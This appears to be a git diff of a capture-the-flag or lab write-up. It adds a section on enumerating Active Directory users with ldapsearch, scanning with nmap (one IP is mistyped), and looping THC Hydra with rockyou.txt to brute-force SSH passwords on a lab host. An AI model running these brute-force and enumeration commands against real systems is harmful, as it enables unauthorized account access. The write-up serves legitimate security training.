@@ -51,6 +51,10 @@ We have reason to believe that some of our employees have weaker than should be 
 
 * [Chris' (that me!) updates to JoomBrute](https://github.com/ChristopherJamesMorton/JoomBrute/blob/patch-1/joombrute.py)
 
+* ldapsearch
+
+* [THC Hyrda](https://github.com/vanhauser-thc/thc-hydra)
+
 ## Challenge
 
 ### Meeting Notes
@@ -147,4 +151,30 @@ If you do this for every user, you will find that tclark does not appear in the 
 Huzzah! 
 
 ![image](https://user-images.githubusercontent.com/94591811/172029369-2f12ef4e-88d2-4930-bfb8-3ff0681a9170.png)
+
+
+### Active Directory Checks
+
+I'm not going to go in-depth over ldapsearch, but you can learn more about how to use the command here, https://devconnected.com/how-to-search-ldap-using-ldapsearch-examples. 
+
+**Pull our users from AD using ldapsearch**:
+I would recommend that you look at the output without the grep commands so you can see the actual ldapsearch results. grep -v ignores strings, in our case we are ignoring any string that ends with $ hence the $ for the last character of the sting, and \ to escape our regex and finally our matching $ character.
+
+Copy your output and save it to a text file called users2.txt.
+
+`ldapsearch -x -b "dc=prettysafeelectronics,dc=io" -H ldap://172.16.30.55 -D "cn=playerone,cn=Users,dc=prettysafeelectronics,dc=io" -W "(objectclass=User)" | grep sAMAccountName | grep -v $\$`
+
+![image](https://user-images.githubusercontent.com/94591811/172062941-27d6faad-b7c7-440a-99cc-2c3f0eeed25d.png)
+
+Next, I had to see what ports to exploit for the AD server using Nmap.
+
+`nmap -Pn 172.16.3055`
+
+![image](https://user-images.githubusercontent.com/94591811/172062748-b38131ac-07ea-46dc-b05b-15701a5c473d.png)
+
+As you can see port 22 is open for SSH connections. Now we can use our user list and hydra to start the attack. Using the following site, https://securitytutorials.co.uk/brute-forcing-passwords-with-thc-hydra, I came up with the command _hydra -t 4 -f -l $USER -P rockyou.txt ssh://172.16.30.55_. Of course, doing this for each user would be slow so let's just reuse our loop.
+
+Run our command in a loop using our user list:
+
+`while read i; do echo -e ${i};hydra -t 4 -f -l ${i} -P rockyou.txt ssh://172.16.30.55;done<users2.txt`
 
